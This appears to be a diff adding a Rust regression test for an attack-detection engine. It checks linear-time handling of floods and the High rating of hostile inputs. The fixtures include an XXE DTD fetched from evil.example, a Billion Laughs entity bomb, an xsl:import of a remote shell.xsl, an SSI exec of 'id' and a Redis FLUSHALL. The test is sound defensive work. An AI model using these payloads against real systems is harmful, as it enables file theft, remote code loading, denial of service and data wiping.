@@ -1429,3 +1429,138 @@ fn batch_4d_shell_template_security_regressions() {
         t1.elapsed()
     );
 }
+
+/// Surgical O(N) DoS and XXE/Billion-Laughs regressions across semantic analysers.
+#[test]
+fn surgical_dos_and_xxe_regressions() {
+    let eng = engine();
+
+    // 1. sql/lexer.rs: unclosed backtick, bracket, and dollar-quote floods stay O(N).
+    let mut named_dollar = String::new();
+    for i in 0..2000 {
+        named_dollar.push_str(&format!("$t{i}$ "));
+    }
+    for (label, payload) in [
+        ("sql unclosed backticks", "`".repeat(32_000)),
+        ("sql unclosed brackets", "[".repeat(32_000)),
+        ("sql unclosed $$", "$$ ".repeat(16_000)),
+        ("sql unique unclosed $tag$", named_dollar),
+    ] {
+        let t = std::time::Instant::now();
+        let _ = eng.inspect(payload.as_bytes());
+        assert!(
+            t.elapsed().as_millis() < 250,
+            "{label} took {:?}",
+            t.elapsed()
+        );
+    }
+
+    // 2. xml/lexer.rs: repeated unclosed `<![CDATA[` with DTD and `<? >` PIs stay O(N).
+    let cdata_flood = format!("{}<!ENTITY a \"b\">", "<![CDATA[".repeat(8_000));
+    let pi_flood = "<?a >".repeat(16_000);
+    for (label, payload) in [("xml cdata flood", cdata_flood), ("xml pi flood", pi_flood)] {
+        let t = std::time::Instant::now();
+        let _ = eng.inspect(payload.as_bytes());
+        assert!(
+            t.elapsed().as_millis() < 250,
+            "{label} took {:?}",
+            t.elapsed()
+        );
+    }
+
+    // 3. xml/mod.rs: spoofed W3C/Apple PUBLIC DTD with attacker SYSTEM URL and
+    //    Billion Laughs preceded by 80 dummy leaf entities.
+    let spoofed_w3c =
+        br#"<!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01//EN" "http://evil.example/xxe.dtd"><a/>"#;
+    assert_eq!(
+        eng.inspect(spoofed_w3c).best.map(|b| b.finding.tier),
+        Some(Tier::High),
+        "spoofed W3C PUBLIC DTD must be High"
+    );
+    let official_w3c = br#"<!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01//EN" "http://www.w3.org/TR/html4/strict.dtd"><html></html>"#;
+    assert!(
+        eng.inspect(official_w3c).best.is_none(),
+        "official W3C PUBLIC DTD must stay clean"
+    );
+    let mut bomb = String::from("<!DOCTYPE x [");
+    for i in 0..80 {
+        bomb.push_str(&format!("<!ENTITY d{i} \"leaf\">"));
+    }
+    bomb.push_str(
+        r#"<!ENTITY a "xxxxxxxxxx"><!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">]><x>&b;</x>"#,
+    );
+    assert_eq!(
+        eng.inspect(bomb.as_bytes()).best.map(|b| b.finding.tier),
+        Some(Tier::High),
+        "Billion Laughs after 80 dummy entities must be High"
+    );
+    let standalone_xsl = br#"<xsl:import href="http://evil.example/shell.xsl"/>"#;
+    assert_eq!(
+        eng.inspect(standalone_xsl).best.map(|b| b.finding.tier),
+        Some(Tier::High),
+        "standalone xsl:import must be High"
+    );
+
+    // 4. code.rs: SSI `<!--#exec ` flood stays O(N) while padded `cmd=` still matches.
+    let ssi_flood = format!("{}-->", "<!--#exec ".repeat(4_000));
+    let t = std::time::Instant::now();
+    let _ = eng.inspect(ssi_flood.as_bytes());
+    assert!(
+        t.elapsed().as_millis() < 250,
+        "code SSI flood took {:?}",
+        t.elapsed()
+    );
+    let padded_ssi = format!("<!--#exec {}cmd=\"id\"-->", " ".repeat(2048));
+    assert_eq!(
+        eng.inspect(padded_ssi.as_bytes())
+            .best
+            .map(|b| b.finding.tier),
+        Some(Tier::High),
+        "padded SSI exec must still match"
+    );
+
+    // 5. nosql/redis.rs: nested `*` RESP flood stays O(N) without heap amplification.
+    let mut resp_flood = String::new();
+    for _ in 0..1_000 {
+        resp_flood.push_str("*2\r\n$1024\r\n");
+    }
+    resp_flood.push_str(&"A".repeat(2048));
+    resp_flood.push_str("\r\nBAD\r\n");
+    let t = std::time::Instant::now();
+    let _ = eng.inspect(resp_flood.as_bytes());
+    assert!(
+        t.elapsed().as_millis() < 250,
+        "redis RESP flood took {:?}",
+        t.elapsed()
+    );
+    assert_eq!(
+        eng.inspect(b"*1\r\n$8\r\nFLUSHALL\r\n")
+            .best
+            .map(|b| b.finding.tier),
+        Some(Tier::High)
+    );
+
+    // 6. shell/posix.rs: many syntax-error segments and substitution bodies stay O(N log N).
+    for (label, payload) in [
+        ("shell dead-range flood", "echo a;)\n".repeat(3_000)),
+        ("shell subst-body flood", "$(a)".repeat(2_000)),
+    ] {
+        let t = std::time::Instant::now();
+        let _ = eng.inspect(payload.as_bytes());
+        assert!(
+            t.elapsed().as_millis() < 250,
+            "{label} took {:?}",
+            t.elapsed()
+        );
+    }
+
+    // 7. xss.rs: `"(//` paren-prose flood stays O(N).
+    let paren_flood = "\"(//".repeat(16_000);
+    let t = std::time::Instant::now();
+    let _ = eng.inspect(paren_flood.as_bytes());
+    assert!(
+        t.elapsed().as_millis() < 250,
+        "xss paren flood took {:?}",
+        t.elapsed()
+    );
+}
